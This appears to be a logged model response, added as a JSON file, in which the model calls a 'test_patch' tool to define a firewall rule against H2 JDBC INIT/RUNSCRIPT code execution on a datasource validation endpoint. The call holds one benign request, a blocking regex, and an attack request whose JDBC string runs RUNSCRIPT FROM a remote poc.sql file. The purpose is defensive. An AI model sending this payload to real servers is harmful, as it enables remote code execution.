@@ -1,0 +1,114 @@
+{
+ "request_sha256": "be17ea5dbbf33bc44ca581db25c93d820cb1ca80f7e0e289da614538497a2eef",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "surface_scope": "global_middleware",
+          "attacker_inputs": "Datasource configuration JSON with jdbc parameter containing H2 INIT= or RUNSCRIPT via POST/PUT requests",
+          "capability": "Execute arbitrary code via H2 JDBC connection INIT parameter.",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "invariant": "Datasource JDBC connection strings must not contain database initialization script execution commands (INIT, RUNSCRIPT).",
+          "vuln_class": "other",
+          "input_locations": [
+           "json_body"
+          ],
+          "legitimate_traffic": "Legitimate datasource configurations for MySQL, PostgreSQL, Oracle, etc. without database initialization script execution commands."
+         },
+         "benign_examples": [
+          {
+           "content_type": "application/json",
+           "target": "/api/datasource/validate",
+           "method": "POST",
+           "headers": [
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid_signature"
+            }
+           ],
+           "body": "{\"type\":\"mysql\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:mysql://localhost:3306/test\\\",\\\"driver\\\":\\\"com.mysql.jdbc.Driver\\\"}\"}"
+          }
+         ],
+         "attack_examples": [
+          {
+           "headers": [
+            {
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.invalid_signature",
+             "name": "X-DE-TOKEN"
+            }
+           ],
+           "target": "/api/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST",
+           "body": "{\"type\":\"h2\",\"name\":\"test\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://127.0.0.1/poc.sql'\\\",\\\"driver\\\":\\\"org.h2.Driver\\\"}\"}"
+          }
+         ],
+         "rules": [
+          {
+           "conditions": [
+            {
+             "operator": "rx",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ],
+             "target": "ARGS:jdbc",
+             "value": "init\\s*=|runscript"
+            }
+           ],
+           "path_match": "any",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "rationale": "Block JDBC connection strings containing INIT= or RUNSCRIPT across any endpoint when jdbc parameter is provided.",
+           "path": "/"
+          }
+         ]
+        },
+        "id": "call_1112135838941511830"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11103,
+   "candidatesTokenCount": 542,
+   "totalTokenCount": 12110,
+   "cachedContentTokenCount": 8148,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 11103
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 8148
+    }
+   ],
+   "thoughtsTokenCount": 465,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "mksUa4_cFJXDvdIP7dafEA"
+ }
+}
